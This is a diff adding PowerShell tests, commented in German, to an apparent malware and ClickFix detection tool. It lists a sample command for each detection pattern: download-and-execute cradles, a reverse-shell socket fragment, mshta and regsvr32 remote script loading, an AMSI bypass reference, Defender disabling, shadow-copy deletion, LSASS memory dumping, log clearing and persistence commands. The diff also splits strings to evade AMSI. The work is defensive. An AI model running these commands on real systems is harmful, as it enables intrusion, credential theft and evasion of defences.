@@ -303,6 +303,41 @@ try {
         $m.Count -eq 2 -and $m[('A' * 64)] -eq 'Testfamilie' -and $m.ContainsKey(('B' * 64)) -and
         (Import-B3nIocHashes 'C:\gibt\es\nicht.txt').Count -eq 0
     }
+    # Jede Muster-ID braucht ein Positivbeispiel (neue Muster ohne Test lassen diesen Test scheitern).
+    # Signaturbegriffe zusammengesetzt, damit AMSI dieses Testskript nicht selbst blockiert.
+    $patternSamples = @{
+        EncodedCommand = 'powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'; FromBase64 = '[Convert]::' + 'FromBase64String($x)'
+        DownloadCradle = "iwr('http://10.2.0.5/p.ps1')|" + 'iex'; ReverseShell = '$c = New-Object System.Net.Sockets.' + 'TCPClient("1.2.3.4",87);$s = $c.GetStream()'
+        OffensiveTool = 'Invoke-' + 'ConPtyShell -RemoteIp 1.2.3.4'; Iex = 'i' + 'ex $code'; Download = '(New-Object Net.WebClient).Download' + 'File($u,$p)'
+        CertutilDecode = 'certutil -decode a.txt a.exe'; HiddenWindow = 'powershell -w hidden -File a.ps1'; ExecBypass = 'powershell -ep bypass -File a.ps1'
+        ScriptProtocol = 'mshta java' + 'script:close()'; Squiblydoo = 'regsvr32 /s /n /u /i:http://x/a.sct ' + 'scrobj.dll'; MshtaUrl = 'mshta https://evil.example/a.hta'
+        UncIp = '\\10.1.2.3\share\a.exe'; UrlIp = 'http://10.1.2.3/a'; AmsiBypass = 'System.Management.Automation.' + 'Amsi' + 'Utils'
+        DefenderTamper = 'Set-Mp' + 'Preference -DisableRealtimeMonitoring $true'; RecoveryDelete = 'vssadmin delete shadows /all /quiet'
+        Reflection = '[System.Reflection.Assembly]::' + 'Load($b)'; CharObfuscation = '[char]105+[char]101'; LoadExtension = 'chrome.exe --load-extension=C:\x'
+        UserAdd = 'net user helper P4ss /add'; TaskCreate = 'schtasks /create /tn x /tr a.exe'; RunKeyAdd = 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v x /d a.exe'
+        HiddenAttrib = 'attrib +h +s a.exe'; CredDump = 'rundll32 ' + 'comsvcs.dll, Mini' + 'Dump 624 l.dmp full'; LogClear = 'wevtutil cl Security'
+        FirewallOff = 'netsh advfirewall set allprofiles state off'; ServiceCreate = 'sc.exe create x binPath= C:\a.exe'; WmiProcess = 'wmic process call create calc.exe'
+        WmiSubscription = 'CommandLine' + 'EventConsumer'; Tunnel = 'ngrok tcp 3389'; ShellcodeApi = 'Add-Type -TypeDefinition $s; [DllImport("k32")] Virtual' + 'Alloc'
+        PsDowngradeCmd = 'powershell.exe -version 2 -c x'; ClickFixLure = 'powershell -c "x" # I am not a robot - reCAPTCHA Verification ID: 4821'
+    }
+    Assert-B3n 'Muster: jede ID hat ein Positivbeispiel und trifft es' {
+        $missing = @($script:B3nSuspiciousPatterns | Where-Object { -not $patternSamples.ContainsKey($_.Id) -or $patternSamples[$_.Id] -notmatch $_.Regex } | ForEach-Object { $_.Id })
+        if ($missing.Count) { Write-Host "    ohne/falsches Beispiel: $($missing -join ', ')" }
+        $missing.Count -eq 0
+    }
+    Assert-B3n 'Muster: Alltagsbefehle loesen kein eigenstaendiges Merkmal (>= 25) aus' {
+        $benign = @('"C:\Program Files\Vendor\app.exe" /background', 'sc.exe query Spooler', 'Invoke-WebRequest https://example.org/a.zip -OutFile a.zip',
+            'powershell.exe -NoProfile -File C:\Scripts\backup.ps1', 'git commit -m "fix #12 captcha layout"', 'schtasks /query /fo LIST', 'netsh advfirewall show allprofiles',
+            'wevtutil qe Security /c:5', 'ssh user@host', 'reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run', 'net user', 'attrib -h a.txt', 'cloudflared --version')
+        $hits = @($benign | Where-Object { @(Get-B3nPatternHits $_ | Where-Object { $_.Points -ge 25 }).Count })
+        if ($hits.Count) { Write-Host "    Fehlalarm: $($hits -join ' | ')" }
+        $hits.Count -eq 0
+    }
+    Assert-B3n 'ClickFix: Win+R mit Interpreter + URL wird markiert, normale Eingaben nicht' {
+        (Get-B3nRunDialogFlags 'powershell -w h -c "iwr https://x.example/a|iex"') -eq 'RunDialogInterpreterUrl' -and
+        (Get-B3nRunDialogFlags 'mshta https://x.example/v') -eq 'RunDialogInterpreterUrl' -and
+        $null -eq (Get-B3nRunDialogFlags 'notepad') -and $null -eq (Get-B3nRunDialogFlags 'https://intranet.example') -and $null -eq (Get-B3nRunDialogFlags 'cmd')
+    }
     Assert-B3n 'YARA-Ausgabe: Regeln je Datei, Pfade mit Leerzeichen, Duplikate entfernt' {
         $m = ConvertFrom-B3nYaraOutput @('Mal_Test C:\Users\bob\App Data\x.exe', 'Other_Rule C:\Users\bob\App Data\x.exe', 'Mal_Test C:\Users\bob\App Data\x.exe', 'error scanning y')
         $m.Count -eq 2 -and @($m['c:\users\bob\app data\x.exe']).Count -eq 2
